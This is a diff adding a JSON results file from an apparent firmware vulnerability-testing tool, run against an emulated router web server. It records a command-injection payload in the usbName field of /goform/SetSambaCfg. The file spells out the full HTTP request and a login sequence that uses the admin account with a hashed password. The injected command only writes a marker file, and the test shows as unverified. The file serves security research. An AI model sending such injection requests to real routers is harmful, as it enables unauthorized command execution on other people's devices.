@@ -1,0 +1,153 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 0,
+    "auth-required": 0,
+    "no-listener": 1,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0,
+    "observation-confirmed": 0,
+    "service-identity-failed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 1,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 0,
+  "control": {
+    "status": "no-listener",
+    "detail": "服务没起来"
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "formSetSambaConf",
+      "address": "0xa5528",
+      "endpoint": "/goform/SetSambaCfg",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "sub_2BA8C",
+      "source_param": "usbName",
+      "sink": "doSystemCmd",
+      "sink_category": "ci",
+      "via": "v9",
+      "verdict": "dynamic_unverified",
+      "rows": [
+        {
+          "req": {
+            "function": "formSetSambaConf",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "usbName",
+            "value": "x'$(echo x>m603170de79)'",
+            "path": "/goform/SetSambaCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "44",
+              "Connection": "close"
+            },
+            "body": "usbName=x%27%24%28echo+x%3Em603170de79%29%27",
+            "channel": "form",
+            "desc": "usbName 塞 24 字节 命令注入"
+          },
+          "pre_requests": [],
+          "result": {
+            "status": "no-listener",
+            "detail": "pre-request sequence needs a shared service session"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/ac15-cached-replay/rootfs/bin/httpd",
+    "binary_sha256": "e9d1b92527c57f24d141fa10a7377237de66a9c4f9c1b83223adfa8f1f1db11d",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "echo x>m603170de79",
+    "check": "m603170de79",
+    "check_search": true,
+    "short_check": "q6",
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/ac15-cached-replay/rootfs",
+    "host": "192.168.0.1",
+    "bootstrap_path": "/main.html",
+    "use_recipes": false,
+    "external_service": true,
+    "multicast_interface": null,
+    "child_signal_monitor": true,
+    "pre_request_scope": "chain",
+    "caller_queue": true,
+    "service_identity_record": true,
+    "service_identity_gate": false,
+    "service_identity_expected": [
+      "/bin/cfmd",
+      "/bin/httpd"
+    ],
+    "pre_requests": {
+      "schema": "mango-dynamic-pre-request/1",
+      "name": "accepted-adapter-auth",
+      "description": "login/auth HTTP sequence from the accepted adapter",
+      "scope": "chain",
+      "steps": [
+        {
+          "method": "GET",
+          "path": "/",
+          "fields": null,
+          "body": null,
+          "headers": {},
+          "dhmapi_without_login": "",
+          "note": "accepted-adapter auth: probe"
+        },
+        {
+          "method": "GET",
+          "path": "/login.html",
+          "fields": null,
+          "body": null,
+          "headers": {},
+          "dhmapi_without_login": "",
+          "note": "accepted-adapter auth: probe"
+        },
+        {
+          "method": "POST",
+          "path": "/login/Auth",
+          "fields": null,
+          "body": "username=admin&password=21232f297a57a5a743894a0e4a801fc3",
+          "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+          },
+          "dhmapi_without_login": "",
+          "note": "accepted-adapter auth: authenticate_http_request"
+        },
+        {
+          "method": "GET",
+          "path": "/",
+          "fields": null,
+          "body": null,
+          "headers": {},
+          "dhmapi_without_login": "",
+          "note": "accepted-adapter auth: authenticate_http_request"
+        }
+      ]
+    }
+  },
+  "generated_at": 1798644818.4743872,
+  "binary": "/home/vboxuser/ac15-cached-replay/rootfs/bin/httpd"
+}
